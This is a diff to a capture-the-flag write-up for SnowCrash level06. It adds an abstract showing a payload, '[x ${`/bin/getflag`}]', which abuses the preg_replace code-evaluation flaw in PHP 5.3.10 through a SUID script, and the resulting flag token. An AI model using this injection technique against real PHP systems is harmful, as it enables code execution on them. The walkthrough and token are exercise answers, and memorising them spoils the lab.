@@ -1,14 +1,19 @@
 # Abstract
 
 ```shell
-[x ${`/bin/getflag`}]
+level06@SnowCrash:~$ echo "[x ${`/bin/getflag`}]" > /tmp/regex.txt
+level06@SnowCrash:~$ ./level06 /tmp/regex.txt
+PHP Notice:  Undefined variable: Check flag.Here is your token : wiok45aaoguiboiki2tuin6ub
+ in /home/user/level06/level06.php(4) : regexp code on line 1
 ```
 
 ***
 
 # Steps
 
-level06.txt
+## Initial indications
+
+In the home directory we find two files: the SUID executeable from _flag06_ `level06` and the following php script `level06.php`
 
 ```shell
 #!/usr/bin/php
@@ -33,6 +38,8 @@ $r = x($argv[1], $argv[2]);
 print $r;
 ?>
 ```
+
+## Script analysis
 
 as we're running on php version 5.3.10 we can use the preg_replace() exploit
 
